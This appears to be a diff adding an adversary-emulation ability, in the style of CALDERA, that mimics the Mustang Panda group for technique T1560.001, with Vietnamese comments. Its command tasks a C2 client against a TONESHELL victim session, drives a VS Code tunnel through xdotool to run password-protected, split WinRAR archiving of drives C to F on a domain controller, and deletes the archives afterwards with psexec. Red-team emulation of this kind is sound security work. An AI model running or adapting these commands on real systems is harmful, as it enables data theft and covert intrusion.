@@ -1,0 +1,62 @@
+- tactic: collection
+  technique_name: Archive via Utility
+  technique_id: T1560.001
+  name: MP-6b WinRAR collect from file server
+  description: 'T1560.001 - rar.exe nen du lieu file server thanh phan doan 250MB
+    [v3: Phuong an B - xdotool go lenh vao terminal VS Code tunnel (parent=Code.exe);
+    khoi {67..70}]'
+  executors:
+  - name: sh
+    platform: linux
+    command: 'set -o pipefail; CS=/opt/kalidev/mustang_panda/Resources/controlServer;
+      VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo
+      "khong co session toneshell cho #{ws.hostname} - bo qua"; exit 0; fi; echo "$VID"
+      > /tmp/toneshell_vid; echo "victim_id=$VID"; python3 $CS/evalsC2client.py --set-and-complete-task
+      $VID ''{"id": 5, "taskNum": 21, "args": "cmd /c copy C:\\Users\\#{user.name}\\Downloads\\files.txt
+      \\\\#{dc.ip}\\C$\\Windows\\Temp\\files.txt /y"}'' || exit 1; sleep 5; export
+      DISPLAY=:0; export XAUTHORITY=${XAUTHORITY:-$HOME/.Xauthority}; WID=$(xdotool
+      search --onlyvisible --name ''Visual Studio Code.*Mozilla Firefox'' | head -n
+      1); if [ -z "$WID" ]; then nohup firefox --new-window ''https://vscode.dev/tunnel/WIN-SERVER''
+      > /dev/null 2>&1 < /dev/null & sleep 60; WID=$(xdotool search --onlyvisible
+      --name ''Visual Studio Code.*Mozilla Firefox'' | head -n 1); fi; xdotool windowactivate
+      --sync $WID 2>/dev/null; sleep 3; xdotool mousemove 800 57 click 1; sleep 3;
+      xdotool key ctrl+r; sleep 45; xdotool key Escape; sleep 2; printf %s ''67..70
+      | %{ $drive = [char]$_; & "C:\Program Files\WinRAR\rar.exe" a -r -v250m -hp#{rar.password}
+      -x*\appdata\ -x*\ProgramData\* -x*\Recovery\* -x''\''''*\System Volume Information\*''\''''
+      -x''\''''*\$RECYCLE.BIN\*''\'''' -x''\''''*\Program Files\*''\'''' -x''\''''*\Program
+      Files (x86)\*''\'''' -x*\Windows\* -x*\Python312\* -x*\crash_dumps\* -x*\PerfLogs\*
+      -n@"C:\Windows\Temp\files.txt" "C:\Windows\Temp\${drive}.rar" "${drive}:\*"
+      }'' > /tmp/mp_cmd_6b.txt; xdotool type --delay 25 --file /tmp/mp_cmd_6b.txt;
+      xdotool key Return; sleep 60; echo ''MP-6b: WinRAR thu thap C-F (path local
+      tren DC)'''
+    code: null
+    language: null
+    build_target: null
+    payloads: []
+    uploads: []
+    timeout: 600
+    parsers: []
+    cleanup:
+    - 'CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py
+      "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell -
+      bo qua cleanup"; exit 0; fi; python3 $CS/evalsC2client.py --set-and-complete-task
+      $VID ''{"id": 5, "taskNum": 58, "timeout": 120, "args": "cmd /c psexec \\\\#{dc.ip}
+      -accepteula cmd /c \"del /f /q C:\\Windows\\Temp\\C.part*.rar & del /f /q C:\\Windows\\Temp\\C.rar
+      & del /f /q C:\\Windows\\Temp\\files.txt\""}'' || exit 1; sleep 3; echo ''cleanup
+      6b: da xoa archive C.part*.rar + files.txt tren DC (ban exfil tren kali giu
+      lai lam bang chung)''
+
+      '
+    variations: []
+    additional_info: {}
+  requirements: []
+  privilege: ''
+  repeatable: false
+  buckets:
+  - collection
+  additional_info: {}
+  access: {}
+  singleton: false
+  plugin: ''
+  delete_payload: true
+  id: 00000000-0000-4000-8000-000000000016
